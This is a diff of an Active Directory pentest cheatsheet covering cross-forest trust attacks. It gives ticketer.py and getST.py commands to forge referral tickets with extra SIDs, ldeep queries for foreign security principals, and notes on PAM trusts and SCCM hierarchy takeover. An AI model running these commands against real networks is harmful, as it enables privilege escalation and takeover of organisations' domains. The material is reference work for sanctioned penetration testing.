+{% code fullWidth="false" %}
 ```bash
 #Referral ticket
 ticketer.py -domain domain.local -domain-sid <domain_SID> -extra-sid <target_domain_SID>-<RID> -aesKey <aes_trust_key> -spn "krbtgt/targetDomain.local" <target_user>
@@ -2320,9 +2425,11 @@ ticketer.py -domain domain.local -domain-sid <domain_SID> -extra-sid <target_dom
 export KRB5CCNAME=./ticket.ccache
 getST.py -k -no-pass -spn CIFS/dc.targetDomain.local -dc-ip <target_DC_IP> targetDomain.local/user
 ```
+{% endcode %}
 
 * If **there is SID filtering**, same thing as above but with **RID > 1000** (for example, Exchange related groups are sometimes highly privileged, and always with a RID > 1000). Otherwise, get the `foreignSecurityPrincipal`. These users of the current domain are also members of the trusting forest, and they can be members of interesting groups:
 
+{% code fullWidth="false" %}
 ```bash
 #These SIDs are members of the target domain
 ldeep ldap -u user1 -p password -d domain.local -s <target_LDAP_server_IP> search '(objectclass=foreignSecurityPrincipal)' | jq '.[].objectSid'
@@ -2330,6 +2437,7 @@ ldeep ldap -u user1 -p password -d domain.local -s <target_LDAP_server_IP> searc
 #The found SIDs can be search in the current forest
 ldeep ldap -u user1 -p password -d domain.local -s <LDAP_server_IP> search '(objectSid=<object_SID>)'
 ```
+{% endcode %}
 
 Then, it is possible to forge an referral ticket for this user and access the target forest with its privileges.
 
@@ -2341,7 +2449,7 @@ If TGT delegation is **enabled** in the trust attributes, it is possible to coer
 
 Additionally, **Selective Authentication must not be enabled** on the trust, and a two ways trust is needed.
 
-How to exploit an [Unconstrained Delegation](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-unconstrained-delega-0).
+How to exploit an [Unconstrained Delegation](active-directory-python.md#unconstrained-delegation).
 
 #### Account Operators Replicating Trust Attack (AORTA)
 
@@ -2349,7 +2457,7 @@ Everything is explained [here](https://specterops.io/blog/2025/06/25/untrustwort
 
 #### Transit across non-transitive trusts
 
-**WARNING** **!** For the moment, this attack has not been tested on Linux with Impacket but only with Rubeus from a Windows machine. The following commands are here for information purpose only and probably need some adjustments. I recommend you to perform this attack with Rubeus (look at the [Active Directory cheatsheet](/books/cheatsheets-82c/page/active-directory#bkmrk-transit-across-non-t)).
+**WARNING** **!** For the moment, this attack has not been tested on Linux with Impacket but only with Rubeus from a Windows machine. The following commands are here for information purpose only and probably need some adjustments. I recommend you to perform this attack with Rubeus (look at the Active Directory cheatsheet).
 
 If a **non-transitive** trust is setup between domains from two different forests (domain A and B for example), users from domain A will be able to access resources in domain B (in case that B trusts A), but will not be able to access resources in other domains that trust domain B (for example, domain C). Non-transitive trusts are setup by default on **External Trusts** for example.
 
@@ -2435,7 +2543,7 @@ ldeep ldap -u user1 -p password -d domain.local -s <LDAP_server_IP> object "Shad
 * `member` - Members from the bastion forest which are mapped to the shadow principal
 * `msDS-ShadowPrincipalSid` - The SID of the principal (user or group) in the user/production forest whose privileges are assgined to the shadow security principal. In our example, it is the Enterpise Admins group in the user forest
 
-These users can access the production forest through the trust with classic workflow (PSRemoting, RDP, etc), or with `SIDHistory` injection since `SIDFiltering` in a **PAM Trust**.
+These users can access the production forest through the trust with classic workflow (PSRemoting, RDP, etc), or with `SIDHistory` injection, since `SIDFiltering` must be disabled in a **PAM Trust**.
 
 ### SCCM Hierarchy takeover
 
@@ -2443,7 +2551,7 @@ In case an organisation has multiple SCCM primary sites dispersed between differ
 
 If it the case, by default the CAS will automatically replicate all the SCCM site admins between all the sites. This means, if you have takeover one site and added a controlled user as SCCM site admin, he will be automatically added as a site admin on all the other site by the CAS, and you can use him to pivote between the sites.
 
-Full explains [here](https://medium.com/specter-ops-posts/sccm-hierarchy-takeover-41929c61e087).
+Full explains \[here]\([https://medium.com/specter-ops-posts/sccm-hierarchy-takeover-41929c61e087](https://medium.com/specter-ops-posts/sccm-hierarchy-takeover-41929c61e087)).
 
 ## Forest Persistence - DCShadow
 
